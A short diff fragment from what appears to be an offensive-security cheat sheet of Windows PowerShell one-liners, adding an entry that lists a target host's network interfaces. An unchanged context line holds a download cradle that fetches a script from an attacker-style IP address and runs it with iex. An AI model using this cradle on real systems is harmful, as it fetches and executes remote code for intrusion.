@@ -134,6 +134,10 @@
 
     $h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://10.10.14.9:8000/ipw.ps1',$false);$h.send();iex $h.responseText
 
+⭕ List target host Interfaces 🔑 **Privileges:** UserLand
+
+    Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address
+
 ⭕ Fetch HTML headers 🔑 **Privileges:** UserLand
 
     cmd /c curl --head "https://example.com"
